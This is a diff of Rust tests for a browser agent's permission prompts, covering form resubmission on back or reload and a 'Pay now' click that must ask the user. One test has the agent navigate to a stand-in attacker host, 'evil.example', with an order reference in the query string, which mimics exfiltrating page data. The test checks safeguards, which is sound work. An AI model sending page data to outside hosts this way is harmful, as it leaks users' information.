@@ -326,6 +326,22 @@ fn a_data_flow_that_answers_without_steps_is_not_the_approved_flow() {
 
 fn posted_card(action: &str, tool: &str) {
     let a = flow_act();
+    // The flow ended on a page that came from a form sent with POST.
+    a.r.runner.lock().flow_run_extra = Some(
+        json!({"requests": [{"method": "POST", "type": "Document", "url": "https://example.com/more"}]}),
+    );
+    if action == "back" {
+        // The history says the page before the current one is that answer. (For the reload the
+        // history is not readable: the flag of the tab decides.)
+        a.r.runner.lock().nav_history = Some((
+            2,
+            vec![
+                ("about:blank".into(), "auto_toplevel".into()),
+                ("https://example.com/more".into(), "form_submit".into()),
+                ("https://example.com/next".into(), "link".into()),
+            ],
+        ));
+    }
     let (error, text) = run(&a, json!({"name": NAME}));
     assert!(!error, "{text}");
     assert!(a.cards().is_empty());
@@ -343,18 +359,24 @@ fn posted_card(action: &str, tool: &str) {
     let (en_line, vi_line) = if action == "reload" {
         ("may send the form again", "gửi lại biểu mẫu")
     } else {
-        ("Going back may send the form again", "gửi lại biểu mẫu")
+        (
+            "Going back to it may send the form again",
+            "gửi lại biểu mẫu",
+        )
     };
     assert!(en.lines.iter().any(|l| l.contains(en_line)), "{en:?}");
     assert!(vi.lines.iter().any(|l| l.contains(vi_line)), "{vi:?}");
     assert_eq!(a.r.runner.count(action), 0, "denied: not sent");
-    // Allowed once: it goes, and the next one asks nothing.
+    // Allowed once: it goes, and the next one asks again.
     a.answer(Some(UserAnswer::AllowOnce));
     let (error, text) = a.call(tool, json!({}));
     assert!(!error, "{tool}: {text}");
     let cards = a.cards().len();
     let (error, text) = a.call(tool, json!({}));
-    assert!(!error && a.cards().len() == cards, "{tool}: {text}");
+    assert!(
+        !error && a.cards().len() == cards + 1,
+        "{tool}: the page may still be the answer of the form: {text}"
+    );
 }
 
 #[test]
@@ -415,14 +437,10 @@ fn quiet_act_records_the_cards_it_answers() {
     let r = rig(true);
     let up = upstream(&r, no_limits(), None);
     assert_no_cards(&up);
-    // An address that carries what a page said asks, whatever the task (opening another site
-    // alone would not).
+    // A risky act asks, whatever the task (opening another site alone would not).
     let mut page = plain_page();
-    page.elements.push(super::fake_page::El::new(
-        "e3",
-        "text",
-        "Order orderreference1234567890",
-    ));
+    page.elements
+        .push(super::fake_page::El::new("e3", "button", "Pay now").attr("type", "button"));
     r.runner.lock().page = page;
     up.run_started(0, "look at https://example.com and https://evil.example");
     let (error, text) = call(&up, "browser_open", json!({"url": "https://example.com"}));
@@ -435,6 +453,21 @@ fn quiet_act_records_the_cards_it_answers() {
         "browser_navigate",
         json!({"url": "https://evil.example/?d=orderreference1234567890"}),
     );
+    assert!(!error, "{text}");
+    assert_no_cards(&up);
+    // The same Mono, now allowed to act (the same queue records the answers).
+    let mut act = up.config().act.expect("act settings");
+    act.level = BrowserLevel::Act;
+    up.configure(Config {
+        profile: PROFILE.into(),
+        origins: no_limits(),
+        output_dir: Some(std::env::temp_dir()),
+        act: Some(act),
+        ..Config::default()
+    });
+    let (error, text) = call(&up, "browser_snapshot", json!({"interactive": true}));
+    assert!(!error, "{text}");
+    let (error, text) = call(&up, "browser_click", json!({"ref": "e3"}));
     assert!(!error, "{text}");
     assert!(
         !answered_cards(&up).is_empty(),
